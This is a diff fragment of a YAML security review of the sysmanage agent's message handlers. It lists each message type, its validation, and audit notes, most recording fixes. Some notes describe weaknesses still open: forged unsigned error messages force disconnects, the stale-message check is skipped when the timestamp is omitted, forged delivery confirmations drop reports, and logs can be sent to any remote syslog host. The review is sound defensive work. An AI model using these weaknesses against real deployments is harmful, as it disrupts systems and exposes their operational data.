+        but means the counter is server-steerable both ways.
+  error:
+    can_do: 'error_type host_not_registered: strike counter; at 3 strikes reset registration
+      state and disconnect to re-register, KEEPING the stored host_id and token until the
+      sealed registration reply replaces them (below 3: just disconnect). host_not_approved:
+      reset send-on-change memory. host_credential_required: re-send system_info on a backoff
+      timer. host_certificate_required/invalid/expired: log and (required/expired) request
+      a new certificate. missing_hostname, queue_error: log. Ignored if its timestamp predates
+      the last registration.'
+    runs_as: agent process
+    validates:
+    - src/sysmanage_agent/communication/message_handler.py:MessageHandler._is_stale_error_message
+      (timestamp older than last registration is ignored)
+    - src/sysmanage_agent/communication/message_handler.py:MessageHandler._handle_host_not_registered
+      (3-strike limit)
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/communication/message_handler.py:MessageHandler._dispatch_received_message
+      note: 'FIXED 2026-12-17 (was medium: three unsigned host_not_registered errors wiped
+        the stored identity even on an enforcing agent): the identity is now kept and only
+        the sealed registration reply replaces it. Left: error is unsigned, so forged ones
+        still disconnect the agent and make it re-register (a nuisance, not an identity
+        change); the stale check is bypassed by omitting the timestamp.'
+    - severity: low
+      where: src/sysmanage_agent/communication/message_handler.py:MessageHandler._handle_server_error
+      note: error message text is logged raw at ERROR with no length bound.
+  host_approved:
+    can_do: Store data.host_id, data.approval_status and data.certificate as the single HostApproval
+      row (all prior rows deleted; host_token kept only if already stored for that host_id),
+      reset the send-on-change memory, kick certificate request + reconnect when approved,
+      re-send system_info.
+    runs_as: agent process (writes the agent's own SQLite DB)
+    validates:
+    - src/sysmanage_agent/communication/command_guard.py:screen
+    - src/security/signed_command.py:verify
+    - src/sysmanage_agent/communication/command_guard.py:_expected_host (stored host id, else
+      the message's own claimed host_id)
+    - src/sysmanage_agent/registration/registration_manager.py:RegistrationManager.store_host_approval
+      (uuid.UUID(host_id) parse only)
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/registration/registration_manager.py:RegistrationManager.store_host_approval
+      note: 'FIXED 2026-12-17: communication/command_guard.py:screen: a signed host_approved must
+        name the host its signature is for (_approval_bound) and verifies against the stored host id
+        (_expected_host), so a different data.host_id is refused and cannot drop the stored token.
+        28.3: before command keys exist an unsigned host_approved is still obeyed (signature
+        model).'
+    - severity: low
+      where: src/sysmanage_agent/registration/registration_manager.py:RegistrationManager.handle_host_approval
+      note: 'FIXED 2026-12-17: registration/registration_manager.py:_approval_fields_ok (from
+        handle_host_approval): status must be approved, pending, rejected or revoked, a certificate
+        a string of at most 64 KiB; anything else is ignored, not stored.'
+  logging_config_update:
+    can_do: 'Replace the agent''s logging overrides from data.logging and rebuild handlers:
+      log_level, native_enabled, native_target (journald/syslog/syslog_remote/eventlog/none),
+      native_identifier, syslog_host, syslog_port, syslog_facility, syslog_protocol. The log
+      FILE path is not server-controlled (config or SYSMANAGE_LOG_DIR only).'
+    runs_as: agent process
+    validates:
+    - src/sysmanage_agent/communication/command_guard.py:screen
+    - src/security/signed_command.py:verify
+    - main.py:SysManageAgent.apply_logging_config (isinstance dict only)
+    - src/sysmanage_agent/utils/native_logging.py:_syslog_remote_handler (port int fallback
+      514, facility name lookup)
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/utils/native_logging.py:_syslog_remote_handler
+      note: '28.3: the secrets part is FIXED 2026-12-17 (message_handler.py:message_receiver
+        DEBUG logs a frame''s size, not the frame; create_message DEBUG logs data keys, not values
+        such as host_token; handle_command logs parameter names only; log_redaction.RedactingFilter
+        on every handler incl. remote syslog), so what can be shipped is the redacted log. Left
+        for 28.3, a design decision: whether the remote syslog TARGET itself needs a host-side
+        allow-list (a sysmanage-agent.yaml list of permitted syslog hosts the server cannot
+        widen); today the server, once signed commands are on, may still send the agent''s
+        operational log (hostnames, package and user names) in cleartext UDP/TCP to any host:port.'
+    - severity: low
+      where: main.py:SysManageAgent.setup_logging
+      note: 'FIXED 2026-12-17: utils/native_logging.py:log_level_name (a valid server level,
+        else the configured level, else INFO; never raises) used by main.py:setup_logging, and
+        native_logging._syslog_format escapes ''%'' in native_identifier. Was: log_level unvalidated
+        (TypeError / ValueError after the old handlers were removed, leaving no handlers) and
+        native_identifier unescaped in the syslog format string.'
+  message_stored:
+    can_do: 'Delivery confirmation: mark matching outbound queue rows completed, or failed
+      with no retry when status is rejected.'
+    runs_as: agent process
+    validates: nothing (not signed)
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/communication/message_handler_queue.py:MessageHandlerQueueMixin.delivery_confirmed
+      note: Unsigned; a forged message_stored can make the agent drop outbound reports it
+        was tracking. Only matters if the channel itself is compromised.
+  ping:
+    can_do: Queue a pong carrying the ping's message_id.
+    runs_as: agent process
+    validates: nothing (not signed)
+    deliberate_rce: false
+    review_notes: []
+  registration_pending:
+    can_do: Reset the send-on-change memory (all reports resent later) and log that approval
+      is pending.
+    runs_as: agent process
+    validates: nothing (not signed)
+    deliberate_rce: false
+    review_notes: []
+  registration_success:
+    can_do: 'Set last_registration_time; if host_id/host_token present: clear the stored identity
+      and store host_id + host_token as approved (approved true) or pending; mark registration
+      confirmed, start initial inventory after a server-chosen splay (capped at MAX_INITIAL_REPORT_WINDOW),
+      kick certificate request/reconnect.'
+    runs_as: agent process (writes the agent's own SQLite DB)
+    validates:
+    - src/sysmanage_agent/registration/registration_manager.py:_splay (window clamped)
+    - src/sysmanage_agent/registration/registration_manager.py:RegistrationManager.store_host_approval
+      (uuid.UUID parse)
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/registration/registration_manager.py:RegistrationManager.handle_registration_success
+      note: 'FIXED 2026-12-17: communication/command_guard.py:_screen_registration: a
+        registration_success that would change a held identity must be signed for the new host over
+        data naming that id and token (or is refused when signatures are required).'
+    - severity: low
+      where: src/sysmanage_agent/registration/registration_manager.py:RegistrationManager.handle_registration_success
+      note: 'FIXED 2026-12-17: RegistrationManager.handle_registration_success checks the host id
+        is a UUID before anything clears the stored identity (and command_guard refuses bad_identity
+        first).'
+not_agent_commands:
+  content_view_sync: 'A federation command from the controller to a site: sysmanage/backend/services/federation_actuation_service.py:_try_content_view_sync
+    handles it on the site and never queues it to an agent.'
